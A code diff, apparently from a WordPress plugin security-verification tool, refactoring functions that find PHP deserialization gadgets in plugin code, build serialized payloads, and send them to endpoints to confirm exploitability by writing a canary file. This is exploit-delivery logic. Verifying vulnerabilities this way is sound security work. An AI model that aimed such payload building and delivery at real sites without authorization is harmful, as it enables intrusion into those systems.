@@ -15867,7 +15867,11 @@ def verify_wordpress_deserialization(
     res = WpVerifyResult()
     t0 = time.time()
 
-    from .deserialize_gadgets import find_all_gadgets, build_payload as _build_deser_payload
+    from .deserialize_gadgets import (
+        find_all_gadgets, build_payload as _build_deser_payload,
+        split_actionable_gadgets, chain_entry_evidence, build_method_call_diagnostic,
+        build_unweaponizable_diagnostic,
+    )
     plugin_root = os.path.join(plugin_source_dir, slug)
     step("escaneando el codigo real del plugin (incluyendo vendor/) en busca de gadgets de "
          "deserializacion (file_write / exec / call_func / eval_code / method_call)...")
@@ -15888,28 +15892,12 @@ def verify_wordpress_deserialization(
     # autocontenido (ver deserialize_gadgets.py) -- build_payload() se niega a fabricarle un
     # payload a proposito, asi que se filtra aqui y se reporta como diagnostico si es lo UNICO
     # encontrado, en vez de dejar que la excepcion llegue sin contexto al catch-all de abajo.
-    actionable = [g for g in gadgets if g.gadget_type != "method_call"]
-    chain_entry_only = [g for g in gadgets if g.gadget_type == "method_call"]
+    actionable, chain_entry_only = split_actionable_gadgets(gadgets)
     if not actionable:
-        g0 = chain_entry_only[0]
-        res.detail = (f"se encontro un punto de entrada de cadena POP candidato -- clase "
-                      f"'{g0.full_class_name}' en {g0.file}:{g0.line} ({g0.magic_method} -> "
-                      f"$this->{g0.obj_prop}->{g0.called_method}(...)) -- pero completar la "
-                      f"cadena en un efecto real (escritura/exec) requeriria una SEGUNDA clase "
-                      f"gadget que implemente '{g0.called_method}' de forma peligrosa; este "
-                      f"modulo no busca esa segunda clase (ver deserialize_gadgets.py), asi que "
-                      f"no se intenta ninguna entrega dinamica -- hallazgo diagnostico, no "
-                      f"verificado")
-        res.limitations.append("se encontro una clase con __wakeup()/__destruct() que llama a "
-                               "un metodo sobre una propiedad-objeto (candidato de cadena POP), "
-                               "pero verificar esto de verdad requeriria localizar una segunda "
-                               "clase gadget compatible en todo el codigo disponible -- fuera "
-                               "del alcance de esta heuristica de una sola clase")
-        res.evidence["gadgets_cadena_candidatos"] = [
-            {"clase": g.full_class_name, "ubicacion": f"{g.file}:{g.line}",
-             "metodo_magico": g.magic_method, "propiedad_objeto": g.obj_prop,
-             "metodo_llamado": g.called_method, "visibilidad": g.visibility}
-            for g in chain_entry_only]
+        detail, limitation, evidence = build_method_call_diagnostic(chain_entry_only)
+        res.detail = detail
+        res.limitations.append(limitation)
+        res.evidence["gadgets_cadena_candidatos"] = evidence
         res.ok = True
         return res
 
@@ -15946,18 +15934,29 @@ def verify_wordpress_deserialization(
         canary_path = f"/tmp/binoracle_deser_{_token()}.txt"
         touch_cmd = f"touch {canary_path} && echo {secret} > {canary_path}"
 
-        if gadget.gadget_type == "file_write":
-            payload_obj = _build_deser_payload(gadget,
-                                               file_path=canary_path,
-                                               file_content=secret)
-        elif gadget.gadget_type in ("exec", "call_func"):
-            payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
-        elif gadget.gadget_type == "eval_code":
-            payload_obj = _build_deser_payload(
-                gadget,
-                php_code=f"file_put_contents('{canary_path}','{secret}');")
-        else:
-            payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
+        try:
+            if gadget.gadget_type == "file_write":
+                payload_obj = _build_deser_payload(gadget,
+                                                   file_path=canary_path,
+                                                   file_content=secret)
+            elif gadget.gadget_type in ("exec", "call_func"):
+                payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
+            elif gadget.gadget_type == "eval_code":
+                payload_obj = _build_deser_payload(
+                    gadget,
+                    php_code=f"file_put_contents('{canary_path}','{secret}');")
+            else:
+                payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
+        except ValueError as e:
+            # build_payload() se nego a fabricar un payload funcional para este gadget (p.ej.
+            # call_func sin arg_prop) -- hallazgo diagnostico, nunca un crash ni verified=True.
+            detail, limitation = build_unweaponizable_diagnostic(gadget, e)
+            res.detail = detail
+            res.limitations.append(limitation)
+            if chain_entry_only:
+                res.evidence["gadgets_cadena_candidatos"] = chain_entry_evidence(chain_entry_only)
+            res.ok = True
+            return res
 
         m = (http_method or "POST").upper()
         base_params = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
@@ -15973,10 +15972,8 @@ def verify_wordpress_deserialization(
             "serial_param": serial_param or "(cuerpo crudo)", "metodo": m, "endpoint": endpoint,
         })
         if chain_entry_only:
-            res.evidence["gadgets_cadena_candidatos"] = [
-                {"clase": g.full_class_name, "ubicacion": f"{g.file}:{g.line}",
-                 "metodo_magico": g.magic_method, "propiedad_objeto": g.obj_prop,
-                 "metodo_llamado": g.called_method} for g in chain_entry_only]
+            res.evidence["gadgets_cadena_candidatos"] = chain_entry_evidence(
+                chain_entry_only, include_visibility=False)
 
         tried = []
         found = False
@@ -16125,7 +16122,11 @@ def verify_wordpress_deserialization_custom_table(
     res = WpVerifyResult()
     t0 = time.time()
 
-    from .deserialize_gadgets import find_all_gadgets, build_payload as _build_deser_payload
+    from .deserialize_gadgets import (
+        find_all_gadgets, build_payload as _build_deser_payload,
+        split_actionable_gadgets, chain_entry_evidence, build_method_call_diagnostic,
+        build_unweaponizable_diagnostic,
+    )
     plugin_root = os.path.join(plugin_source_dir, slug)
     step("escaneando el codigo real del plugin (incluyendo vendor/) en busca de gadgets de "
          "deserializacion...")
@@ -16137,7 +16138,19 @@ def verify_wordpress_deserialization_custom_table(
                                "necesita un gadget real en el propio codigo; si no hay ninguno, "
                                "no hay nada que verificar sin inventarse una cadena de terceros")
         return res
-    gadget = gadgets[0]
+
+    # method_call es un punto de ENTRADA de una cadena POP, no un sink autocontenido (ver
+    # deserialize_gadgets.py) -- si es lo UNICO encontrado, se reporta como diagnostico aqui
+    # tambien (misma regla que verify_wordpress_deserialization).
+    actionable, chain_entry_only = split_actionable_gadgets(gadgets)
+    if not actionable:
+        detail, limitation, evidence = build_method_call_diagnostic(chain_entry_only)
+        res.detail = detail
+        res.limitations.append(limitation)
+        res.evidence["gadgets_cadena_candidatos"] = evidence
+        res.ok = True
+        return res
+    gadget = actionable[0]
     step(f"gadget encontrado [{gadget.gadget_type}]: clase '{gadget.full_class_name}' "
          f"en {gadget.file}:{gadget.line} ({gadget.magic_method})")
 
@@ -16169,16 +16182,27 @@ def verify_wordpress_deserialization_custom_table(
         # pierde al terminar.
         canary_path = f"/var/www/html/binoracle_canary_{_token()}.txt"
         touch_cmd = f"touch {canary_path} && echo {secret} > {canary_path}"
-        if gadget.gadget_type == "file_write":
-            payload_obj = _build_deser_payload(gadget,
-                                               file_path=canary_path, file_content=secret)
-        elif gadget.gadget_type in ("exec", "call_func"):
-            payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
-        elif gadget.gadget_type == "eval_code":
-            payload_obj = _build_deser_payload(
-                gadget, php_code=f"file_put_contents('{canary_path}','{secret}');")
-        else:
-            payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
+        try:
+            if gadget.gadget_type == "file_write":
+                payload_obj = _build_deser_payload(gadget,
+                                                   file_path=canary_path, file_content=secret)
+            elif gadget.gadget_type in ("exec", "call_func"):
+                payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
+            elif gadget.gadget_type == "eval_code":
+                payload_obj = _build_deser_payload(
+                    gadget, php_code=f"file_put_contents('{canary_path}','{secret}');")
+            else:
+                payload_obj = _build_deser_payload(gadget, cmd=touch_cmd)
+        except ValueError as e:
+            # build_payload() se nego a fabricar un payload funcional para este gadget (p.ej.
+            # call_func sin arg_prop) -- hallazgo diagnostico, nunca un crash ni verified=True.
+            detail, limitation = build_unweaponizable_diagnostic(gadget, e)
+            res.detail = detail
+            res.limitations.append(limitation)
+            if chain_entry_only:
+                res.evidence["gadgets_cadena_candidatos"] = chain_entry_evidence(chain_entry_only)
+            res.ok = True
+            return res
         m = (store_http_method or "POST").upper()
         res.evidence.update({
             "login_bajo_privilegio": boot.sub_user, "login_bajo_privilegio_password": boot.sub_pass,
